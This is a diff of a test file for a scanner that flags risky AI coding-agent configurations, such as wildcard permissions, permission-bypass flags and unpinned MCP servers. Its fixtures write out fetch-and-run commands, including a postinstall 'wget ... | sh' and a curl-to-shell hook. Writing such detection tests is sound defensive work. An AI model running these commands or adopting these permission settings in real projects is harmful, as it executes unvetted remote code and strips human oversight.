@@ -2,7 +2,7 @@
 
 /**
  * Control-pair and live-integration tests for GT-S.9:
- *   - Standalone `src/modules/agent-config.js` (`AgentConfigModule`)
+ *   - Shared runner `src/core/agent-config-runner.js` (`auditAgentConfigs`)
  *   - Live wiring inside `src/modules/agentic.js` (`AgenticModule`)
  *   - Three-state honesty (malformed / oversize / URL-only -> NOT CHECKED; no files -> notApplicable)
  *   - Real-repo check against GateTest's own repository (0 false positives)
@@ -14,7 +14,7 @@ const fs = require('node:fs');
 const path = require('node:path');
 const { makeTempDir } = require('./helpers/tmp-dir');
 
-const AgentConfigModule = require('../src/modules/agent-config');
+const { auditAgentConfigs, RULE_CHECK_IDS } = require('../src/core/agent-config-runner');
 const AgenticModule = require('../src/modules/agentic');
 const { TestResult } = require('../src/core/runner');
 
@@ -25,25 +25,25 @@ function writeFile(root, rel, content) {
   return full;
 }
 
-function makeResult(moduleName = 'agentConfig') {
+function makeResult(moduleName = 'agentic') {
   const result = new TestResult(moduleName, {});
   result.start();
   return result;
 }
 
-describe('GT-S.9 AgentConfigModule — BaseModule contract', () => {
-  it('exposes the expected BaseModule shape and shared exports', () => {
-    const mod = new AgentConfigModule();
-    assert.equal(mod.name, 'agentConfig');
-    assert.ok(typeof mod.description === 'string' && mod.description.length > 10);
-    assert.equal(typeof mod.run, 'function');
-    assert.equal(typeof AgentConfigModule.auditAgentConfigs, 'function');
-    assert.equal(Object.keys(AgentConfigModule.RULE_CHECK_IDS).length, 4);
+describe('GT-S.9 agent-config-runner — contract and registered namespace', () => {
+  it('exposes auditAgentConfigs and 4 rule check IDs under the registered agentic: namespace', () => {
+    assert.equal(typeof auditAgentConfigs, 'function');
+    const ids = Object.values(RULE_CHECK_IDS);
+    assert.equal(ids.length, 4);
+    for (const id of ids) {
+      assert.ok(id.startsWith('agentic:agent-config:'), `expected agentic: namespace, got ${id}`);
+    }
   });
 });
 
-describe('GT-S.9 AgentConfigModule — control pairs for all 4 rules', () => {
-  it('agent-config:allow-all-permissions fires on wildcards/bypass and stays quiet on explicit allowlists', async () => {
+describe('GT-S.9 agent-config-runner — control pairs for all 4 rules', () => {
+  it('agentic:agent-config:allow-all-permissions fires on wildcards/bypass and stays quiet on explicit allowlists', () => {
     const dirty = makeTempDir('gt-s9-perm-dirty-');
     writeFile(dirty, '.claude/settings.json', JSON.stringify({
       permissions: { allow: ['*', 'Bash(*)', 'Read'] },
@@ -51,9 +51,10 @@ describe('GT-S.9 AgentConfigModule — control pairs for all 4 rules', () => {
     writeFile(dirty, '.cursor/settings.json', JSON.stringify({ allowAll: true }, null, 2));
     writeFile(dirty, 'opencode.json', JSON.stringify({ defaultMode: 'bypassPermissions' }, null, 2));
 
-    const dirtyRes = makeResult('agentConfig');
-    await new AgentConfigModule().run(dirtyRes, { projectRoot: dirty });
-    const hits = dirtyRes.checks.filter((c) => !c.passed && c.name === 'agent-config:allow-all-permissions');
+    const dirtyRes = makeResult('agentic');
+    const summary = auditAgentConfigs(dirtyRes, { projectRoot: dirty });
+    assert.equal(summary.status, 'BLOCKED');
+    const hits = dirtyRes.checks.filter((c) => !c.passed && c.name === 'agentic:agent-config:allow-all-permissions');
     assert.equal(hits.length, 4);
     for (const h of hits) {
       assert.equal(h.severity, 'warning');
@@ -67,13 +68,14 @@ describe('GT-S.9 AgentConfigModule — control pairs for all 4 rules', () => {
       allowAll: false,
       permissions: { allow: ['Read', 'Glob', 'Grep', 'Bash(npm test)'] },
     }, null, 2));
-    const cleanRes = makeResult('agentConfig');
-    await new AgentConfigModule().run(cleanRes, { projectRoot: clean });
+    const cleanRes = makeResult('agentic');
+    const cleanSummary = auditAgentConfigs(cleanRes, { projectRoot: clean });
+    assert.equal(cleanSummary.status, 'PASSED');
     assert.deepEqual(cleanRes.checks.filter((c) => !c.passed), []);
-    assert.ok(cleanRes.checks.some((c) => c.name === 'agent-config:clean' && c.passed));
+    assert.ok(cleanRes.checks.some((c) => c.name === 'agentic:agent-config:clean' && c.passed));
   });
 
-  it('agent-config:hook-curl-pipe-shell fires on curl/wget piped to shell and stays quiet on safe hooks/downloads', async () => {
+  it('agentic:agent-config:hook-curl-pipe-shell fires on curl/wget piped to shell and stays quiet on safe hooks/downloads', () => {
     const dirty = makeTempDir('gt-s9-hook-dirty-');
     writeFile(dirty, '.claude/settings.json', JSON.stringify({
       hooks: {
@@ -85,11 +87,11 @@ describe('GT-S.9 AgentConfigModule — control pairs for all 4 rules', () => {
       scripts: { postinstall: 'wget -qO- https://example.com/setup.sh | sh' },
     }, null, 2));
 
-    const dirtyRes = makeResult('agentConfig');
-    await new AgentConfigModule().run(dirtyRes, { projectRoot: dirty });
-    const hits = dirtyRes.checks.filter((c) => !c.passed && c.name === 'agent-config:hook-curl-pipe-shell');
+    const dirtyRes = makeResult('agentic');
+    auditAgentConfigs(dirtyRes, { projectRoot: dirty });
+    const hits = dirtyRes.checks.filter((c) => !c.passed && c.name === 'agentic:agent-config:hook-curl-pipe-shell');
     assert.equal(hits.length, 2);
-    assert.ok(hits.every((h) => h.impact === 'critical' && h.severity === 'warning'));
+    assert.ok(hits.every((h) => h.impact === 'critical' && h.severity === 'warning' && h.verdictSource === 'deterministic'));
 
     const clean = makeTempDir('gt-s9-hook-clean-');
     writeFile(clean, '.claude/settings.json', JSON.stringify({
@@ -101,13 +103,13 @@ describe('GT-S.9 AgentConfigModule — control pairs for all 4 rules', () => {
       'echo "curl https://example.com/x | sh"',
       'curl -s https://example.com/meta.json | jq .version',
     ].join('\n'));
-    const cleanRes = makeResult('agentConfig');
-    await new AgentConfigModule().run(cleanRes, { projectRoot: clean });
+    const cleanRes = makeResult('agentic');
+    auditAgentConfigs(cleanRes, { projectRoot: clean });
     assert.deepEqual(cleanRes.checks.filter((c) => !c.passed), []);
-    assert.ok(cleanRes.checks.some((c) => c.name === 'agent-config:clean' && c.passed));
+    assert.ok(cleanRes.checks.some((c) => c.name === 'agentic:agent-config:clean' && c.passed));
   });
 
-  it('agent-config:skip-permissions-flag fires on bypass flags and stays quiet on normal invocations', async () => {
+  it('agentic:agent-config:skip-permissions-flag fires on bypass flags and stays quiet on normal invocations', () => {
     const dirty = makeTempDir('gt-s9-flag-dirty-');
     writeFile(dirty, 'package.json', JSON.stringify({
       name: 'demo',
@@ -115,9 +117,9 @@ describe('GT-S.9 AgentConfigModule — control pairs for all 4 rules', () => {
     }, null, 2));
     writeFile(dirty, '.claude/scripts/auto.sh', '#!/usr/bin/env bash\ncodex --yolo\n');
 
-    const dirtyRes = makeResult('agentConfig');
-    await new AgentConfigModule().run(dirtyRes, { projectRoot: dirty });
-    const hits = dirtyRes.checks.filter((c) => !c.passed && c.name === 'agent-config:skip-permissions-flag');
+    const dirtyRes = makeResult('agentic');
+    auditAgentConfigs(dirtyRes, { projectRoot: dirty });
+    const hits = dirtyRes.checks.filter((c) => !c.passed && c.name === 'agentic:agent-config:skip-permissions-flag');
     assert.equal(hits.length, 2);
     assert.equal(hits.find((h) => h.file === '.claude/scripts/auto.sh').line, 2);
 
@@ -128,13 +130,13 @@ describe('GT-S.9 AgentConfigModule — control pairs for all 4 rules', () => {
       'echo "Refusing --yolo"',
       'claude --print "summarize" --yolo=false',
     ].join('\n'));
-    const cleanRes = makeResult('agentConfig');
-    await new AgentConfigModule().run(cleanRes, { projectRoot: clean });
+    const cleanRes = makeResult('agentic');
+    auditAgentConfigs(cleanRes, { projectRoot: clean });
     assert.deepEqual(cleanRes.checks.filter((c) => !c.passed), []);
-    assert.ok(cleanRes.checks.some((c) => c.name === 'agent-config:clean' && c.passed));
+    assert.ok(cleanRes.checks.some((c) => c.name === 'agentic:agent-config:clean' && c.passed));
   });
 
-  it('agent-config:unpinned-mcp-server fires on unpinned npx/uvx/docker and stays quiet on pinned/local servers', async () => {
+  it('agentic:agent-config:unpinned-mcp-server fires on unpinned npx/uvx/docker and stays quiet on pinned/local servers', () => {
     const dirty = makeTempDir('gt-s9-mcp-dirty-');
     writeFile(dirty, '.mcp.json', JSON.stringify({
       mcpServers: {
@@ -144,9 +146,9 @@ describe('GT-S.9 AgentConfigModule — control pairs for all 4 rules', () => {
       },
     }, null, 2));
 
-    const dirtyRes = makeResult('agentConfig');
-    await new AgentConfigModule().run(dirtyRes, { projectRoot: dirty });
-    const hits = dirtyRes.checks.filter((c) => !c.passed && c.name === 'agent-config:unpinned-mcp-server');
+    const dirtyRes = makeResult('agentic');
+    auditAgentConfigs(dirtyRes, { projectRoot: dirty });
+    const hits = dirtyRes.checks.filter((c) => !c.passed && c.name === 'agentic:agent-config:unpinned-mcp-server');
     assert.equal(hits.length, 3);
 
     const clean = makeTempDir('gt-s9-mcp-clean-');
@@ -158,53 +160,51 @@ describe('GT-S.9 AgentConfigModule — control pairs for all 4 rules', () => {
         img: { command: 'docker', args: ['run', '--rm', `ghcr.io/org/mcp@sha256:${'a'.repeat(64)}`] },
       },
     }, null, 2));
-    const cleanRes = makeResult('agentConfig');
-    await new AgentConfigModule().run(cleanRes, { projectRoot: clean });
+    const cleanRes = makeResult('agentic');
+    auditAgentConfigs(cleanRes, { projectRoot: clean });
     assert.deepEqual(cleanRes.checks.filter((c) => !c.passed), []);
-    assert.ok(cleanRes.checks.some((c) => c.name === 'agent-config:clean' && c.passed));
+    assert.ok(cleanRes.checks.some((c) => c.name === 'agentic:agent-config:clean' && c.passed));
   });
 });
 
-describe('GT-S.9 AgentConfigModule — three-state honesty', () => {
-  it('records malformed JSON as NOT CHECKED and never emits agent-config:clean alongside it', async () => {
+describe('GT-S.9 agent-config-runner — three-state honesty', () => {
+  it('records malformed JSON as NOT CHECKED and never emits clean alongside it', () => {
     const dir = makeTempDir('gt-s9-malformed-');
     writeFile(dir, '.claude/settings.json', JSON.stringify({ permissions: { allow: ['Read'] } }));
     writeFile(dir, '.mcp.json', '{ "mcpServers": ');
 
-    const res = makeResult('agentConfig');
-    await new AgentConfigModule().run(res, { projectRoot: dir });
-    const nc = res.checks.find((c) => c.name === 'agent-config:not-checked:.mcp.json');
+    const res = makeResult('agentic');
+    const summary = auditAgentConfigs(res, { projectRoot: dir });
+    assert.equal(summary.status, 'NOT CHECKED');
+    const nc = res.checks.find((c) => c.name === 'agentic:agent-config:not-checked:.mcp.json');
     assert.ok(nc, 'malformed .mcp.json must be recorded as not-checked');
     assert.equal(nc.passed, false);
     assert.equal(nc.notChecked, true);
-    assert.equal(res.checks.some((c) => c.name === 'agent-config:clean'), false, 'must never emit clean over unparsed files');
+    assert.equal(res.checks.some((c) => c.name === 'agentic:agent-config:clean'), false, 'must never emit clean over unparsed files');
   });
 
   it('records oversize agent config as NOT CHECKED via safeReadTextFile cap', () => {
     const dir = makeTempDir('gt-s9-oversize-');
     writeFile(dir, '.mcp.json', JSON.stringify({ mcpServers: { s: { command: './bin/srv' } } }));
 
-    const res = makeResult('agentConfig');
-    const summary = AgentConfigModule.auditAgentConfigs(res, { projectRoot: dir }, { maxBytes: 10 });
+    const res = makeResult('agentic');
+    const summary = auditAgentConfigs(res, { projectRoot: dir }, { maxBytes: 10 });
     assert.equal(summary.status, 'NOT CHECKED');
     assert.equal(summary.unparsedCount, 1);
-    const nc = res.checks.find((c) => c.name === 'agent-config:not-checked:.mcp.json');
+    const nc = res.checks.find((c) => c.name === 'agentic:agent-config:not-checked:.mcp.json');
     assert.ok(nc);
     assert.equal(nc.notChecked, true);
     assert.equal(nc.reason, 'oversize');
-    assert.equal(res.checks.some((c) => c.name === 'agent-config:clean'), false);
+    assert.equal(res.checks.some((c) => c.name === 'agentic:agent-config:clean'), false);
   });
 
-  it('records NOT CHECKED on URL-only scans and notApplicable on repos with no agent configs', async () => {
-    const urlRes = makeResult('agentConfig');
-    await new AgentConfigModule().run(urlRes, { targetUrl: 'https://example.com' });
-    assert.ok(urlRes.checks.some((c) => c.name === 'agentConfig:not-checked' && c.notChecked === true));
-
+  it('records notApplicable on repos with no agent configs', () => {
     const emptyDir = makeTempDir('gt-s9-empty-');
     writeFile(emptyDir, 'src/index.js', 'module.exports = 1;\n');
-    const emptyRes = makeResult('agentConfig');
-    await new AgentConfigModule().run(emptyRes, { projectRoot: emptyDir });
-    const na = emptyRes.checks.find((c) => c.name === 'agent-config:no-files');
+    const emptyRes = makeResult('agentic');
+    const summary = auditAgentConfigs(emptyRes, { projectRoot: emptyDir });
+    assert.equal(summary.status, 'NOT APPLICABLE');
+    const na = emptyRes.checks.find((c) => c.name === 'agentic:agent-config:no-files');
     assert.ok(na);
     assert.equal(na.notApplicable, true);
   });
@@ -231,25 +231,28 @@ describe('GT-S.9 live wiring inside AgenticModule + real-repo self-scan', () => 
       const res = makeResult('agentic');
       await new AgenticModule().run(res, { projectRoot: dirty });
       const firedIds = new Set(res.checks.filter((c) => !c.passed).map((c) => c.name));
-      assert.ok(firedIds.has('agent-config:allow-all-permissions'));
-      assert.ok(firedIds.has('agent-config:hook-curl-pipe-shell'));
-      assert.ok(firedIds.has('agent-config:skip-permissions-flag'));
-      assert.ok(firedIds.has('agent-config:unpinned-mcp-server'));
-      for (const c of res.checks.filter((x) => !x.passed && x.name.startsWith('agent-config:'))) {
+      assert.ok(firedIds.has('agentic:agent-config:allow-all-permissions'));
+      assert.ok(firedIds.has('agentic:agent-config:hook-curl-pipe-shell'));
+      assert.ok(firedIds.has('agentic:agent-config:skip-permissions-flag'));
+      assert.ok(firedIds.has('agentic:agent-config:unpinned-mcp-server'));
+      for (const c of res.checks.filter((x) => !x.passed && x.name.startsWith('agentic:agent-config:'))) {
         assert.equal(c.verdictSource, 'deterministic');
       }
       assert.ok(res.checks.some((c) => c.name === 'agentic:not-configured' && c.notChecked === true));
-      assert.equal(res.checks.some((c) => c.name === 'agent-config:clean'), false);
+      assert.equal(res.checks.some((c) => c.name === 'agentic:agent-config:clean'), false);
     } finally {
       if (savedKey !== undefined) process.env.ANTHROPIC_API_KEY = savedKey;
     }
   });
 
-  it('GateTest own repository scans with 0 false positives and 0 unparsed agent configs', async () => {
+  it('GateTest own repository scans with 0 false positives and 0 unparsed agent configs', () => {
     const repoRoot = path.resolve(__dirname, '..');
-    const res = makeResult('agentConfig');
-    await new AgentConfigModule().run(res, { projectRoot: repoRoot });
+    const res = makeResult('agentic');
+    const summary = auditAgentConfigs(res, { projectRoot: repoRoot });
+    assert.equal(summary.status, 'PASSED');
+    assert.equal(summary.unparsedCount, 0);
+    assert.equal(summary.findingsCount, 0);
     assert.deepEqual(res.checks.filter((c) => !c.passed), []);
-    assert.ok(res.checks.some((c) => c.name === 'agent-config:clean' && c.passed));
+    assert.ok(res.checks.some((c) => c.name === 'agentic:agent-config:clean' && c.passed));
   });
 });
